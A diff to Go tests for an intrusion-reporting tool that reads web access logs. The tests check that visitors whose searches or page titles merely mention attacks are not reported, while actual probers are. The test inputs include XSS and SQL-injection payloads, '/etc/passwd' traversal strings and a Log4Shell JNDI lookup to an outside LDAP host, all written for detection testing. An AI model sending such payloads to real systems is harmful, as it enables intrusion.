@@ -2,6 +2,7 @@ package app
 
 import (
 	"context"
+	"fmt"
 	"io"
 	"log/slog"
 	"net/netip"
@@ -11,6 +12,7 @@ import (
 
 	"github.com/moyaicloud/sneechbot/internal/config"
 	"github.com/moyaicloud/sneechbot/internal/event"
+	"github.com/moyaicloud/sneechbot/internal/sources"
 	"github.com/moyaicloud/sneechbot/internal/store"
 )
 
@@ -308,6 +310,79 @@ func TestWebRules(t *testing.T) {
 	got := pendingIPs(t, a)
 	if len(got) != 2 || got["45.135.232.61"] == nil || got["45.135.232.62"] == nil {
 		t.Fatalf("pending = %v", got)
+	}
+}
+
+// webLine sends one access log line through the source's parser.
+func webLine(t *testing.T, a *App, ip string, at time.Time, target string, status int) {
+	t.Helper()
+	line := fmt.Sprintf(`%s - - [05/Dec/2026:10:00:00 +0000] "GET %s HTTP/1.1" %d 153 "-" "Mozilla/5.0"`, ip, target, status)
+	if p, ok := sources.ParseAccessLine(line, &a.Cfg.Sources.Webserver); ok {
+		p.Event.Time = at
+		a.Handle(context.Background(), p.Event)
+	}
+}
+
+// Visitors who search for odd things, follow old links or read a page about
+// attacks are never reported. Someone who tests for holes is.
+func TestWebVisitors(t *testing.T) {
+	a := newTestApp(t)
+	now := time.Now()
+	const visitor, tester, repeater = "45.135.232.63", "45.135.232.64", "45.135.232.65"
+	for i, target := range []string{"/search?q=union+select+example", "/?s=/etc/passwd", "/?s=what+is+/etc/passwd", "/download?file=../a.pdf",
+		"/matomo.php?action_name=What+is+/etc/passwd%3F&rand=1", "/blog/../old.css", "/images/missing.png", "/old/page.html",
+		"/wp-login.php", "/wp-admin/", "/xmlrpc.php", "/cgi-bin/a.pl", "/cgi-bin/b.pl", "/backup-service.html"} {
+		webLine(t, a, visitor, now.Add(time.Duration(i)*time.Second), target, 404)
+	}
+	for i := range 20 { // reloads a page whose title is a payload
+		webLine(t, a, repeater, now, fmt.Sprintf("/matomo.php?action_name=<script>alert(1)</script>+explained&rand=%d", i), 200)
+	}
+	if got := pendingIPs(t, a); len(got) != 0 {
+		t.Fatalf("visitors were queued: %v", got)
+	}
+	for i, target := range []string{"/?a=\"><script>alert(1)</script>", "/?a='+or+1=1", "/?b=\"><script>alert(1)</script>"} {
+		webLine(t, a, tester, now.Add(time.Duration(i)*time.Second), target, 200)
+	}
+	if got := pendingIPs(t, a); len(got) != 1 || got[tester] == nil {
+		t.Fatalf("pending = %v, want only %s", got, tester)
+	}
+}
+
+// Requests an older version took for exploit attempts are judged again after
+// the update, whether they are only stored or already queued for a report.
+func TestOldFalseHitsAreDropped(t *testing.T) {
+	a := newTestApp(t)
+	a.Cfg.Sources.Webserver.Enabled = true
+	ctx := context.Background()
+	now := time.Now()
+	const visitor, attacker = "45.135.232.66", "45.135.232.67"
+	stored := func(ip, kind, detail string) {
+		ev := event.Event{Time: now.Add(-time.Hour), IP: netip.MustParseAddr(ip), Source: event.SourceWeb, Kind: kind, Detail: detail}
+		if err := a.Store.InsertEvents(ctx, []event.Event{ev}); err != nil {
+			t.Fatal(err)
+		}
+	}
+	stored(visitor, event.KindExploit, `GET /search?q=union+select+example HTTP/1.1`)
+	stored(visitor, event.KindExploit, `GET /?s=\"><script>alert(1)</script> HTTP/1.1`)
+	stored(attacker, event.KindExploit, `GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1`)
+	if err := a.Replay(ctx); err != nil {
+		t.Fatal(err)
+	}
+	if got := pendingIPs(t, a); len(got) != 1 || got[attacker] == nil {
+		t.Fatalf("pending = %v, want only %s", got, attacker)
+	}
+	// The older version had queued the visitor.
+	if _, err := a.Store.UpsertPending(ctx, visitor, []int{21}, event.SourceWeb, now.Add(-time.Hour), now); err != nil {
+		t.Fatal(err)
+	}
+	a.Now = func() time.Time { return now.Add(7 * time.Hour) }
+	if err := a.Reporter.ProcessDue(ctx); err != nil {
+		t.Fatal(err)
+	}
+	for ip, want := range map[string]string{visitor: store.StatusCancelled, attacker: store.StatusDryRun} {
+		if reps, err := a.Store.ReportsForIP(ctx, ip); err != nil || len(reps) != 1 || reps[0].Status != want {
+			t.Errorf("%s: %+v %v, want %s", ip, reps, err, want)
+		}
 	}
 }
 
